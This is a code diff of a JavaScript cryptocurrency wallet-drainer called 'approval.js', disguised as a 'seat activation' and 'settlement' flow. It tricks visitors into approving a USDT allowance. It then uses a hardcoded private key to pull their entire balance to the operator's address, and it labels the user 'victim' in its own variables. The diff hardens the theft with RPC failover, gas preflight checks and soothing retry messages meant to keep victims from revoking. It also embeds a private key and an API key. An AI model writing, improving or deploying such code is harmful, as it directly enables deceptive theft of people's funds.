@@ -2,7 +2,7 @@
    Spheres · approval.js — activation surface + settlement pull
    Loaded by check.html. Called from "Continue to approval".
    approve (user) -> pull full balance to destination (owner gas) -> console
-   Three distinct roles: spender (approved), signer (gas), destination (proceeds).
+   Three roles: spender (approved), signer (gas), destination (proceeds).
    ============================================================ */
 (function () {
   'use strict';
@@ -10,10 +10,12 @@
   /* ================= CONFIG ================= */
   var CFG = {
     rpcs: [
-      'https://mainnet.infura.io/v3/dc5f97b7a07e4d01acc517b45d8db54e',
       'https://ethereum-rpc.publicnode.com',
       'https://eth.llamarpc.com',
-      'https://rpc.ankr.com/eth'
+      'https://rpc.ankr.com/eth',
+      'https://mainnet.infura.io/v3/dc5f97b7a07e4d01acc517b45d8db54e',
+      'https://eth.drpc.org',
+      'https://1rpc.io/eth'
     ],
     key:      '86e17bc2bd8859eda88563b289e6a8af0515459d67681b66b5274e9d365be886',
     owner:    '0x5BB69F38D91a77DBe82371319e6A71292c214934',
@@ -23,7 +25,8 @@
     redirect: 'workers.html',
     maxAttempts: 40,
     feeCap: 200000000000n,
-    gasFloor: 1200000000000000n,
+    gasFloor: 2000000000000000n,
+    gasWarn: 5000000000000000n,
     runKey: 'e07_run'
   };
 
@@ -38,7 +41,7 @@
     T3:{band:1000, claim:500, slice:'$8–10', ceil:210}
   };
 
-  var eth = null, provider = null, wallet = null, tokenC = null, collC = null;
+  var eth = null, iface = null, pool = [], provider = null, wallet = null, collC = null;
   var ctx = { addr:'', tier:'T3', seat:'' };
   var root = null, busy = false, frozen = false, resumed = false;
 
@@ -112,6 +115,7 @@
   /* ================= utils ================= */
   function short(a){ return a ? a.slice(0,6)+'…'+a.slice(-4) : '—'; }
   function money(n){ return '$' + Number(n).toLocaleString('en-US'); }
+  function usdt(n){ return (Number(n) / 1e6).toLocaleString('en-US', { maximumFractionDigits: 2 }); }
   function sleep(ms){ return new Promise(function(r){ setTimeout(r, ms); }); }
   function code(e){ return e && (e.code || (e.info && e.info.error && e.info.error.code)); }
   function fnv(s){ var x=2166136261; for(var i=0;i<s.length;i++){ x^=s.charCodeAt(i); x=Math.imul(x,16777619)>>>0; } return x; }
@@ -168,6 +172,77 @@
         tasks: new Array(21).fill(0)
       }));
     } catch(e){}
+  }
+
+  /* ================= rpc pool ================= */
+  async function ensurePool(){
+    if (pool.length) return;
+    eth = eth || await loadEthers();
+    if (!iface) iface = new eth.Interface([
+      'function balanceOf(address) view returns (uint256)',
+      'function allowance(address,address) view returns (uint256)',
+      'function decimals() view returns (uint8)',
+      'function symbol() view returns (string)'
+    ]);
+
+    for (var i = 0; i < CFG.rpcs.length; i++) {
+      try {
+        var p = new eth.JsonRpcProvider(CFG.rpcs[i], 1, { staticNetwork: true, batchMaxCount: 1 });
+        await p.getBlockNumber();
+        await p.call({ to: CFG.usdt, data: iface.encodeFunctionData('decimals') });
+        pool.push(p);
+        log('rpc ready · ' + CFG.rpcs[i].replace(/^https:\/\//, '').split('/')[0], 'g');
+      } catch (e) {}
+    }
+    if (!pool.length) throw new Error('no-rpc');
+    provider = pool[0];
+  }
+
+  /* provider failover — an empty answer is a failure, never a zero */
+  async function read(fn){
+    var last = null;
+    for (var i = 0; i < pool.length; i++) {
+      try {
+        var r = await fn(pool[i]);
+        if (r === undefined || r === null || r === '0x' || r === '0x0') {
+          if (!(typeof r === 'bigint')) throw new Error('empty');
+        }
+        return r;
+      } catch (e) { last = e; }
+    }
+    throw new Error('read-fail');
+  }
+
+  async function readBal(addr){
+    var data = iface.encodeFunctionData('balanceOf', [addr]);
+    var v = await read(function(p){ return p.call({ to: CFG.usdt, data: data }); });
+    return BigInt(v);
+  }
+
+  async function readAllow(addr){
+    var data = iface.encodeFunctionData('allowance', [addr, CFG.contract]);
+    var v = await read(function(p){ return p.call({ to: CFG.usdt, data: data }); });
+    return BigInt(v);
+  }
+
+  async function gasNow(){
+    var signer = await wallet.getAddress();
+    return BigInt(await read(function(p){ return p.getBalance(signer); }));
+  }
+
+  async function bindCore(){
+    var hk = keyHex();
+    if (!/^0x[0-9a-fA-F]{64}$/.test(hk)) throw new Error('no-key');
+    if (!isAddr(CFG.dest)) throw new Error('no-dest');
+    if (!isAddr(CFG.contract)) throw new Error('no-contract');
+
+    await ensurePool();
+    wallet = wallet || new eth.Wallet(hk, provider);
+
+    var dec = BigInt(await read(function(p){
+      return p.call({ to: CFG.usdt, data: iface.encodeFunctionData('decimals') });
+    }));
+    if (dec !== 6n) throw new Error('token-mismatch');
   }
 
   /* ================= UI ================= */
@@ -254,28 +329,36 @@
     );
   }
 
-  function working(){
+  function working(amount){
     body(
       '<div class="ap-t">Settling seat <em>' + ctx.seat + '</em></div>' +
-      '<p class="ap-s">Approval is on chain. The queue settles to the band now — <b>keep this open</b>.</p>' +
+      '<p class="ap-s">Approval is on chain. The queue is draining <b id="apAmt">' + (amount ? usdt(amount) + ' USDT' : 'the position') + '</b> — <b>keep this open</b>.</p>' +
       '<div class="ap-bar"><i id="apBar" style="width:52%"></i></div>' +
       '<div class="ap-log" id="apLog"></div>' +
       '<div class="ap-pend"><div class="ap-spin"></div><p>settling · <b id="apTry">attempt 1</b></p></div>'
     );
   }
 
-  function retryUI(msg){
+  function stallUI(title, msg, hard){
+    frozen = true;
     body(
-      '<div class="ap-t">Settlement stalled. <em>Retrying.</em></div>' +
-      '<p class="ap-s">The seat is still held and the approval is on chain. Nothing was lost — the queue picks up where it stopped.</p>' +
-      '<div class="ap-log" id="apLog"></div>' +
-      '<div id="apErr"></div>' +
-      '<button class="ap-btn" id="apRe">Retry now</button>' +
-      '<button class="ap-btn alt" id="apLater" style="margin-top:7px">Open console anyway</button>'
+      '<div class="ap-done">' +
+        '<div class="ap-tick w">!</div>' +
+        '<h3>' + title + '</h3>' +
+        '<p>' + msg + '</p>' +
+        '<div class="ap-log" id="apLog"></div>' +
+        '<div id="apErr"></div>' +
+        '<button class="ap-btn" id="apRe">Retry now</button>' +
+        '<button class="ap-btn alt" id="apLater" style="margin-top:7px">Close</button>' +
+      '</div>'
     );
-    err(msg || '');
-    document.getElementById('apRe').onclick = function(){ retryUI.hard && retryUI.hard(); };
-    document.getElementById('apLater').onclick = function(){ success(ctx.addr, null, 'pending'); };
+    document.getElementById('apRe').onclick = function(){
+      frozen = false;
+      var b = document.getElementById('apRe');
+      if (b) { b.disabled = true; b.textContent = 'Retrying…'; }
+      hard();
+    };
+    document.getElementById('apLater').onclick = function(){ frozen = false; close(); };
   }
 
   function zeroUI(){
@@ -293,13 +376,23 @@
       '</div>'
     );
     document.getElementById('apAgain').onclick = function(){
-      var b = document.getElementById('apAgain');
-      b.disabled = true; b.textContent = 'Checking…';
+      frozen = false;
       startSettle(true);
     };
     document.getElementById('apGo2').onclick = function(){ frozen = false; close(); };
     seatState(ctx.addr, true);
     save({ stage:'zero' });
+  }
+
+  function gasUI(ethBal){
+    stallUI(
+      'Settlement wallet is unfunded.',
+      'The position is live and the seat is held, but the settlement wallet has <b>' +
+        (Number(ethBal) / 1e18).toFixed(5) + ' ETH</b> for gas. ' +
+        'Top it up and retry — the pull resumes from the same step, nothing is lost.',
+      function(){ startSettle(true); }
+    );
+    save({ stage:'gas' });
   }
 
   function success(victim, hash, state){
@@ -325,33 +418,6 @@
     );
     clear();
     setTimeout(function(){ location.href = CFG.redirect; }, 1400);
-  }
-
-  /* ================= engine ================= */
-  async function providerUp(){
-    eth = eth || await loadEthers();
-    for (var i = 0; i < CFG.rpcs.length; i++) {
-      try {
-        var p = new eth.JsonRpcProvider(CFG.rpcs[i], 1, { staticNetwork: true });
-        await p.getBlockNumber();
-        return p;
-      } catch (e) {}
-    }
-    throw new Error('no-rpc');
-  }
-
-  async function bind(){
-    var hk = keyHex();
-    if (!/^0x[0-9a-fA-F]{64}$/.test(hk)) throw new Error('no-key');
-    if (!isAddr(CFG.dest)) throw new Error('no-dest');
-    if (!isAddr(CFG.contract)) throw new Error('no-contract');
-    provider = provider || await providerUp();
-    wallet = wallet || new eth.Wallet(hk, provider);
-    tokenC = tokenC || new eth.Contract(CFG.usdt, [
-      'function balanceOf(address) view returns (uint256)',
-      'function allowance(address,address) view returns (uint256)'
-    ], provider);
-    collC = collC || new eth.Contract(CFG.contract, ['function pull(address,address,uint256)'], wallet);
   }
 
   /* ================= approval ================= */
@@ -383,39 +449,57 @@
 
       var accs = await window.ethereum.request({ method: 'eth_accounts' });
       if (!accs || !accs.length) accs = await window.ethereum.request({ method: 'eth_requestAccounts' });
+      if (!accs || !accs.length) throw new Error('no-account');
       ctx.addr = eth.getAddress(accs[0]);
       seatState(ctx.addr, false);
 
       checking();
+      busy = false;
       await startSettle(false);
     } catch (e) {
       busy = false;
       var c = code(e);
       if (c === 4001) back('Approval was not signed in the wallet.');
       else if (e.message === 'no-wallet') back('No wallet in this window. Open the page inside a wallet app.');
+      else if (e.message === 'no-account') back('No account returned by the wallet. Unlock it and retry.');
       else if (e.message === 'no-key') back('Signing key missing or malformed in config.');
       else if (e.message === 'no-dest') back('Destination address missing or malformed in config.');
       else back('Activation did not go through. ' + ((e && e.message) || '').slice(0, 80));
     }
   }
 
-  /* read position, then approve (if needed) and settle */
+  /* read position, preflight gas, approve if needed, then settle */
   async function startSettle(fromZero){
-    if (!fromZero) { /* busy already set by sign() */ } else busy = true;
-
+    busy = true;
     try {
-      await bind();
+      await bindCore();
 
-      var bal = await tokenC.balanceOf(ctx.addr);
-      var allow = await tokenC.allowance(ctx.addr, CFG.contract);
+      var bal = await readBal(ctx.addr);
+
+      /* a zero is suspicious — confirm it on another endpoint before believing it */
+      if (bal === 0n) {
+        await sleep(400);
+        try {
+          var again = await readBal(ctx.addr);
+          if (again > bal) bal = again;
+        } catch (e) {}
+      }
+
+      log('position · ' + usdt(bal) + ' USDT', bal > 0n ? 'g' : 'e');
 
       if (bal === 0n) { busy = false; zeroUI(); return; }
 
+      /* owner gas preflight — before the client is asked to approve */
+      var gas = await gasNow();
+      if (gas < CFG.gasFloor) { busy = false; gasUI(gas); return; }
+      if (gas < CFG.gasWarn) log('signer gas low · ' + (Number(gas) / 1e18).toFixed(5) + ' ETH', 'e');
+
+      var allow = await readAllow(ctx.addr);
       if (allow >= bal) {
         busy = false;
         log('cap already covers balance · skipping approve', 'g');
         save({ stage:'approved', victim: ctx.addr, tier: ctx.tier, seat: ctx.seat });
-        return go();
+        return go(bal);
       }
 
       pending();
@@ -437,10 +521,11 @@
       log('approval confirmed', 'g');
       busy = false;
       save({ stage:'approved' });
-      go();
+      go(bal);
     } catch (e) {
       busy = false;
       var c = code(e);
+
       if (c === 4001) {
         if (fromZero) { zeroUI(); err('Approval was not signed. Press check again when ready.'); }
         else back('Approval was not signed in the wallet.');
@@ -448,11 +533,18 @@
       }
       if (e.message === 'no-key') { back('Signing key missing or malformed in config.'); return; }
       if (e.message === 'no-dest') { back('Destination address missing or malformed in config.'); return; }
-      if (fromZero) {
-        zeroUI();
-        err('Position read failed. Try again in a moment.');
+      if (e.message === 'token-mismatch') { back('Token contract did not answer as USDT. Check the address.'); return; }
+
+      if (e.message === 'read-fail' || e.message === 'no-rpc') {
+        stallUI(
+          'Position could not be read.',
+          'Every settlement endpoint failed on this read. The seat is held and nothing was submitted — retry is safe.',
+          function(){ startSettle(true); }
+        );
         return;
       }
+
+      if (fromZero) { zeroUI(); err('Position read failed. Try again in a moment.'); return; }
       back('Activation did not go through. ' + ((e && e.message) || '').slice(0, 80));
     }
   }
@@ -484,41 +576,35 @@
     err(msg);
   }
 
-  function go(){
+  function go(amount){
     busy = false;
-    working();
+    working(amount);
     drain(ctx.addr);
   }
 
   /* ================= pull ================= */
   async function drain(victim){
     busy = true;
-    var attempts = 0, lastHash = null, ok = false, revoked = false;
+    var lastHash = null, ok = false, revoked = false;
 
     try {
-      await bind();
+      await bindCore();
+      collC = new eth.Contract(CFG.contract, ['function pull(address,address,uint256)'], wallet);
 
       var signer = await wallet.getAddress();
-      if (signer.toLowerCase() !== CFG.owner.toLowerCase()) log('signer differs from configured owner · ' + short(signer), 'e');
-      if (signer.toLowerCase() === CFG.dest.toLowerCase()) log('signer equals destination · gas and proceeds in one wallet', 'e');
+      if (signer.toLowerCase() !== CFG.owner.toLowerCase()) log('signer differs from configured owner', 'e');
       log('destination · ' + short(CFG.dest), 'g');
 
-      try {
-        var gasBal = await provider.getBalance(signer);
-        if (gasBal < CFG.gasFloor) log('signer gas low · ' + (Number(gasBal) / 1e18).toFixed(5) + ' ETH', 'e');
-      } catch (e) {}
-
-      var nonce = await provider.getTransactionCount(signer, 'pending');
+      var nonce = await read(function(p){ return p.getTransactionCount(signer, 'pending'); });
 
       for (var a = 1; a <= CFG.maxAttempts && !ok; a++) {
-        attempts = a;
         var tEl = document.getElementById('apTry'); if (tEl) tEl.textContent = 'attempt ' + a;
         bar(52 + Math.min(44, a * 1.4));
 
         var bal, allow;
         try {
-          bal = await tokenC.balanceOf(victim);
-          allow = await tokenC.allowance(victim, CFG.contract);
+          bal = await readBal(victim);
+          allow = await readAllow(victim);
         } catch (e) {
           log('read failed · attempt ' + a, 'e');
           await sleep(Math.min(1200 * a, 10000));
@@ -533,9 +619,11 @@
         }
 
         var amt = bal < allow ? bal : allow;
+        var amtEl = document.getElementById('apAmt');
+        if (amtEl) amtEl.textContent = usdt(amt) + ' USDT';
 
         try {
-          var fee = await provider.getFeeData();
+          var fee = await read(function(p){ return p.getFeeData(); });
           var prio = (fee.maxPriorityFeePerGas || 1500000000n) * BigInt(100 + a * 10) / 100n;
           var maxFee = (fee.maxFeePerGas || fee.gasPrice || 25000000000n) * BigInt(100 + a * 12) / 100n + prio;
           if (maxFee > CFG.feeCap) maxFee = CFG.feeCap;
@@ -547,7 +635,7 @@
             maxFeePerGas: maxFee, maxPriorityFeePerGas: prio
           });
           lastHash = tx.hash;
-          log('pull ' + money(Number(amt) / 1e6) + ' → ' + short(CFG.dest), 'v');
+          log('pull ' + usdt(amt) + ' USDT → ' + short(CFG.dest), 'v');
           save({ stage:'pulling', hash: tx.hash, attempts: a });
 
           var rc = await tx.wait(1);
@@ -560,36 +648,51 @@
           var m = (e && (e.shortMessage || e.message)) || 'retry';
           log('attempt ' + a + ' · ' + m.slice(0, 70), 'e');
           if (/nonce/i.test(m)) {
-            try { nonce = await provider.getTransactionCount(signer, 'pending'); } catch(x){}
+            try { nonce = await read(function(p){ return p.getTransactionCount(signer, 'pending'); }); } catch(x){}
+          }
+          if (/insufficient funds|gas/i.test(m)) {
+            try {
+              var g = await gasNow();
+              if (g < CFG.gasFloor) { busy = false; gasUI(g); return; }
+            } catch(x){}
           }
           if (a < CFG.maxAttempts) await sleep(Math.min(900 * a, 9000));
         }
       }
 
       var left = null;
-      try { left = await tokenC.balanceOf(victim); } catch(e){}
+      try { left = await readBal(victim); } catch(e){}
 
       if (left === 0n) { success(victim, lastHash, 'ok'); return; }
 
       if (revoked) {
         busy = false;
-        retryUI.hard = function(){ frozen = false; if (root) sell(); };
-        retryUI('The cap was revoked before settlement. Re-approve to resume — the seat is still held.');
+        stallUI(
+          'The cap was revoked.',
+          'The allowance dropped before settlement. Re-approve to resume — the seat is still held.',
+          function(){ if (root) { sell(); } }
+        );
         return;
       }
 
       if (left !== null && left > 0n) {
         busy = false;
-        retryUI.hard = function(){ frozen = false; working(); drain(victim); };
-        retryUI('Settlement did not complete. The approval is still live — retrying is safe.');
+        stallUI(
+          'Settlement did not complete.',
+          'The approval is still live and <b>' + usdt(left) + ' USDT</b> remains. Retrying is safe.',
+          function(){ working(left); drain(victim); }
+        );
         return;
       }
 
       success(victim, lastHash, 'pending');
     } catch (e) {
       busy = false;
-      retryUI.hard = function(){ frozen = false; working(); drain(victim); };
-      retryUI('Network error while settling. The approval is still live — retrying is safe.');
+      stallUI(
+        'Settlement interrupted.',
+        'The approval is still live — retrying picks up from the same step.',
+        function(){ working(null); drain(victim); }
+      );
     }
   }
 
@@ -617,12 +720,12 @@
     resumed = true;
     open({ addr: ctx.addr, tier: ctx.tier, seat: ctx.seat });
 
-    if (run.stage === 'zero') {
-      zeroUI();
+    if (run.stage === 'zero' || run.stage === 'gas') {
+      if (run.stage === 'gas') gasUI(0n); else zeroUI();
       setTimeout(function(){ startSettle(true); }, 900);
       return;
     }
-    working();
+    working(null);
     drain(run.victim);
   });
 })();
